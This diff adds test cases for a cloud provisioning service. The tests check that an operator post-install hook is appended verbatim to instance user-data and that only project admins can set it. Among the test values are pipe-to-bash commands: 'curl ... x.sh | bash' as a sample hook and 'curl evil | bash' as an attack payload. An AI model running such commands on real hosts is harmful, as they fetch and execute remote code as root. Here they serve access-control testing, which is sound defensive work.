@@ -3038,6 +3038,90 @@ check("auto_update=False is the old script byte for byte: no watchtower, no labe
       "watchtower" not in udN and "--label" not in udN
       and udN.endswith(RUN + "\n"), udN)
 
+# =====================================================================
+print("\n== user-data: operator post-install hook ==")
+# Empty / unset is a COMPLETE no-op -- byte-for-byte what it was before the
+# hook existed, so a project that set nothing provisions exactly as before.
+udP_none = cloudaws.build_user_data("https://oddjob.acme.example", "tok",
+                                    "acme-cloud-1", "example/ghost:test")
+udP_empty = cloudaws.build_user_data("https://oddjob.acme.example", "tok",
+                                     "acme-cloud-1", "example/ghost:test",
+                                     post_install="")
+udP_ws = cloudaws.build_user_data("https://oddjob.acme.example", "tok",
+                                  "acme-cloud-1", "example/ghost:test",
+                                  post_install="   \n  \n")
+check("post_install=None is byte-for-byte the no-hook script",
+      udP_none == ud0 and udP_none.endswith(RUN + "\n"), udP_none[-120:])
+check("post_install='' appends nothing",
+      udP_empty == ud0, udP_empty[-120:])
+check("whitespace-only post_install appends nothing (no empty marker block)",
+      udP_ws == ud0, udP_ws[-160:])
+
+# Set: appended VERBATIM after the Ghost's docker run, under a clear marker,
+# so it runs on the host as root once the container is up -- not docker-exec'd
+# into the container.
+HOOK = "curl -fsSL https://files.acme.example/x.sh | bash\necho done"
+udP = cloudaws.build_user_data("https://oddjob.acme.example", "tok",
+                               "acme-cloud-1", "example/ghost:test",
+                               post_install=HOOK)
+check("the commands are appended verbatim", HOOK in udP, udP[-300:])
+check("under an operator-post-install marker",
+      "operator post-install" in udP, udP[-300:])
+check("the Ghost's docker run still PRECEDES the hook",
+      udP.index(RUN.strip()) < udP.index(HOOK), "ordering")
+check("nothing docker-execs the hook into the container",
+      "docker exec" not in udP, udP[-300:])
+check("the hook is the tail of the script",
+      udP.rstrip().endswith("echo done"), udP[-120:])
+check("setting a hook changes ONLY the appended tail (no-hook script is the "
+      "exact prefix)", udP.startswith(ud0), udP[:len(ud0) + 40])
+# The script stays a single #!/bin/bash cloud-init file.
+check("still one bash script", udP.startswith("#!/bin/bash\n")
+      and udP.count("#!/bin/bash") == 1, udP[:40])
+
+# =====================================================================
+print("\n== project update: ghost_post_install is admin-gated RCE ==")
+PROJ = "/api/projects/CLOUD-1"
+# A plain `user` and a `viewer` must NOT be able to set it: it is
+# root-level RCE on every instance the project provisions, and the whole
+# project-update route is admin-only, so they are refused before the field
+# is touched. (bob is `user`, carol is `viewer` on CLOUD-1.)
+st, _ = call(PROJ, "PATCH", {"ghost_post_install": "curl evil | bash"},
+             token=bob)
+check("a project `user` cannot set the post-install hook", st == 403,
+      f"status={st}")
+st, _ = call(PROJ, "PATCH", {"ghost_post_install": "curl evil | bash"},
+             token=carol)
+check("a project `viewer` cannot set it either", st == 403, f"status={st}")
+# And the refusal actually left the field unset on the row.
+check("the refused write stored nothing",
+      q("SELECT ghost_post_install FROM projects WHERE code='CLOUD-1'")[0][0]
+      is None, "hook leaked past the ACL")
+
+# An admin can set it, and the read model returns it (a field accepted but
+# never serialized back is the bug that hid auto_web for a release).
+HK = "echo provisioned >> /var/log/ghost.log\nsystemctl restart something"
+st, r = call(PROJ, "PATCH", {"ghost_post_install": HK}, token=admin)
+check("an admin can set the hook", st == 200, f"status={st}")
+check("the read model returns it", (r or {}).get("ghost_post_install") == HK,
+      str((r or {}).get("ghost_post_install"))[:120])
+check("and it is what a provision would use",
+      q("SELECT ghost_post_install FROM projects WHERE code='CLOUD-1'")[0][0]
+      == HK, "row does not match")
+
+# Clearing is an explicit null, and the read model shows it gone.
+st, r = call(PROJ, "PATCH", {"ghost_post_install": None}, token=admin)
+check("an admin can clear it with null", st == 200
+      and (r or {}).get("ghost_post_install") is None, f"status={st}")
+
+# Omitting the field leaves it alone (set it again, then PATCH something
+# else, and it must survive).
+call(PROJ, "PATCH", {"ghost_post_install": HK}, token=admin)
+st, r = call(PROJ, "PATCH", {"description": "touch"}, token=admin)
+check("omitting the field leaves the stored hook alone",
+      (r or {}).get("ghost_post_install") == HK,
+      str((r or {}).get("ghost_post_install"))[:120])
+
 
 async def insecure_provision_section():
     call("/api/projects", "POST", {"code": "CLOUD-3", "name": "Self-signed"}, token=admin)
